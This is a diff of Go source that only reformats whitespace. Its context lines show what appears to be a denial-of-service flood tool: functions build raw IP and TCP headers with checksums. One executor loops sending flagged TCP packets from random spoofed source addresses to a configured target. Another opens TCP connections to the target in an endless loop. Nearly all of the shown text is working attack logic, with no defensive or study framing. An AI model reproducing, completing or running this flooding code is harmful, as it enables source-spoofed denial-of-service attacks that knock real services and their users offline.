@@ -23,7 +23,7 @@ func BuildIPHeader(SrcIP, DstIP string, Protocol byte, PayloadLen int) []byte {
     H := make([]byte, 20)
     H[0] = 0x45
     H[1] = 0x00
-    binary.BigEndian.PutUint16(H[2:4], uint16(20+20+PayloadLen))
+    binary.BigEndian.PutUint16(H[2:4], uint16(20 + 20 + PayloadLen))
     binary.BigEndian.PutUint16(H[4:6], uint16(random.RandomInt(1, 65535)))
     H[6] = 0x40
     H[7] = 0x00
@@ -49,14 +49,14 @@ func BuildTCPHeader(SrcIP, DstIP string, DstPort uint16, Flags byte, Payload []b
     T[13] = Flags
     binary.BigEndian.PutUint16(T[14:16], 65535)
 
-    Pseudo := make([]byte, 12+len(T)+len(Payload))
+    Pseudo := make([]byte, 12 + len(T)+len(Payload))
     copy(Pseudo[0:4], net.ParseIP(SrcIP).To4())
     copy(Pseudo[4:8], net.ParseIP(DstIP).To4())
     Pseudo[8] = 0
     Pseudo[9] = 6
     binary.BigEndian.PutUint16(Pseudo[10:12], uint16(len(T)+len(Payload)))
     copy(Pseudo[12:], T)
-    copy(Pseudo[12+len(T):], Payload)
+    copy(Pseudo[12 + len(T):], Payload)
     Cksum := random.CalculateChecksum(Pseudo)
     binary.BigEndian.PutUint16(T[16:18], Cksum)
     return T
@@ -74,9 +74,9 @@ func RawTCPExecutor(Cfg *methods.Config, Flags byte, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         SrcIP := random.RandomIP()
         TCP := BuildTCPHeader(SrcIP, Cfg.IP, uint16(Cfg.Port), Flags, nil)
@@ -94,9 +94,9 @@ func TCPConnectExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     Addr := fmt.Sprintf("%s:%d", Cfg.IP, Cfg.Port)
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
         Conn, Err := net.DialTimeout("tcp", Addr, 3*time.Second)
         if Err != nil {
